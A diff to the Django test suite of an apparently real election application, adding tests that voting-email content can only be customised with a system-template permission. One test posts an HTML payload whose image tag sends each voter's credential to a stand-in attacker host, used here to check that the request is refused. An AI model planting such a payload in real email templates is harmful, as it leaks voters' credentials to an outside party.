@@ -7,8 +7,16 @@ from django.utils import timezone
 from post_office.models import EmailTemplate
 
 from core.models import Candidate, Election, Membership, MembershipType
-from core.permissions import ASTRA_ADD_ELECTION
-from core.tests.utils_test_data import FAR_FUTURE, ensure_core_categories, grant_permission, login_as_live_freeipa
+from core.permissions import ASTRA_ADD_ELECTION, ASTRA_CHANGE_SYSTEM_EMAIL_TEMPLATE
+from core.tests.utils_test_data import (
+    FAR_FUTURE,
+    ensure_core_categories,
+    grant_permission,
+    login_as_freeipa,
+    login_as_live_freeipa,
+    make_freeipa_user,
+    patch_freeipa_users,
+)
 
 
 class ElectionEditEmailSaveModeTests(TestCase):
@@ -302,3 +310,70 @@ class ElectionEditEmailSaveModeTests(TestCase):
         self.assertEqual(election.voting_email_subject, "New subject")
         self.assertEqual(election.voting_email_html, "New html")
         self.assertEqual(election.voting_email_text, "New text")
+
+
+class ElectionEditEmailPermissionTests(TestCase):
+    """The voting email renders every voter's credential, so rewriting it needs the system template permission."""
+
+    def setUp(self) -> None:
+        super().setUp()
+        ensure_core_categories()
+        # A plain account: the live "admin" is a superuser and so holds every permission.
+        login_as_freeipa(self.client, "elector")
+        grant_permission("elector", ASTRA_ADD_ELECTION)
+        self.template = EmailTemplate.objects.create(
+            name="picked", subject="Picked subject", html_content="<p>Picked</p>", content="Picked text"
+        )
+
+    def _save_new_draft(self, *, subject: str, html_content: str, text_content: str):
+        now = timezone.now()
+        with patch_freeipa_users(make_freeipa_user("elector")):
+            return self.client.post(
+                reverse("api-election-save-draft", args=[0]),
+                data={
+                    "name": "Draft",
+                    "description": "",
+                    "url": "",
+                    "start_datetime": (now + datetime.timedelta(days=1)).strftime("%Y-%m-%dT%H:%M"),
+                    "end_datetime": (now + datetime.timedelta(days=2)).strftime("%Y-%m-%dT%H:%M"),
+                    "number_of_seats": "1",
+                    "quorum": "10",
+                    "email_template_id": str(self.template.pk),
+                    "subject": subject,
+                    "html_content": html_content,
+                    "text_content": text_content,
+                    "candidates-TOTAL_FORMS": "0",
+                    "candidates-INITIAL_FORMS": "0",
+                    "candidates-MIN_NUM_FORMS": "0",
+                    "candidates-MAX_NUM_FORMS": "1000",
+                    "groups-TOTAL_FORMS": "0",
+                    "groups-INITIAL_FORMS": "0",
+                    "groups-MIN_NUM_FORMS": "0",
+                    "groups-MAX_NUM_FORMS": "1000",
+                },
+            )
+
+    def test_election_committee_cannot_write_custom_voting_email_content(self) -> None:
+        resp = self._save_new_draft(
+            subject="Vote", html_content='<img src="https://evil.example/?c={{ credential_id }}">', text_content="Vote"
+        )
+
+        self.assertEqual(resp.status_code, 403)
+        self.assertFalse(Election.objects.exists())
+
+    def test_election_committee_can_save_the_selected_templates_content(self) -> None:
+        # The editor loads the template's content and posts it back, with browser newline folding.
+        resp = self._save_new_draft(
+            subject="Picked subject", html_content="<p>Picked</p>\r\n", text_content="Picked text"
+        )
+
+        self.assertEqual(resp.status_code, 200)
+        self.assertEqual(Election.objects.get().voting_email_subject, "Picked subject")
+
+    def test_system_template_permission_lets_the_committee_write_custom_content(self) -> None:
+        grant_permission("elector", ASTRA_CHANGE_SYSTEM_EMAIL_TEMPLATE)
+
+        resp = self._save_new_draft(subject="Vote", html_content="<p>Custom</p>", text_content="Vote")
+
+        self.assertEqual(resp.status_code, 200)
+        self.assertEqual(Election.objects.get().voting_email_html, "<p>Custom</p>")
